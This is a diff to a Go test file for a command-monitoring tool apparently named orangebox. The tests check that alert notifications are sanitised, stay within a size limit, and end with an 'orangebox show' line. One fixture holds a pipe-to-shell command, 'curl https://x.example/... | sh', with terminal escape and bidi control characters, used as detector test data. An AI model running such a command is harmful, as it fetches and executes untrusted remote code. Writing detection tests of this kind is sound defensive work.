@@ -194,7 +194,8 @@ func TestNotifyFiltersAndFormats(t *testing.T) {
 			title: "orangebox: high pipe-to-shell",
 			body: "pipeline output is run by sh\\u202e\n" +
 				"curl https://x.example/a?b=1&amp;c=2 | sh\\u001b[2J\\r\\n&lt;b&gt;bold&lt;/b&gt;\n" +
-				"/home/dev/&lt;proj&gt;",
+				"/home/dev/&lt;proj&gt;\n" +
+				"orangebox show 9",
 			critical: false,
 		},
 		{title: "orangebox: critical oversight-tamper", body: "touches /etc/orangebox", critical: true},
@@ -231,6 +232,24 @@ func TestNotifyFiltersAndFormats(t *testing.T) {
 	}
 	if !reflect.DeepEqual(got, wantSummaries) {
 		t.Fatalf("summaries = %+v\nwant %+v", got, wantSummaries)
+	}
+}
+
+// TestFormatNamesTheEntry: a notification holds the head of a command at
+// most, so its last line is the command that prints the entry whole.
+func TestFormatNamesTheEntry(t *testing.T) {
+	long := strings.Repeat("x", 4000)
+	_, body := format(Alert{
+		CWD: "/home/dev/proj", Summary: long,
+		Finding: detect.Finding{Rule: "pipe-to-shell", Severity: detect.High, Message: long, Ref: 18446744073709551615},
+	})
+	parts := strings.Split(body, "\n")
+	if len(parts) != 4 || parts[3] != "orangebox show 18446744073709551615" || len(body) > bodyMax {
+		t.Fatalf("body of %d bytes ends in %q", len(body), parts[len(parts)-1])
+	}
+	// A finding of the daemon's own is about no entry.
+	if _, body := format(Alert{Finding: detect.Finding{Rule: "intake-flood", Severity: detect.High, Message: "m"}}); body != "m" {
+		t.Fatalf("body = %q", body)
 	}
 }
 
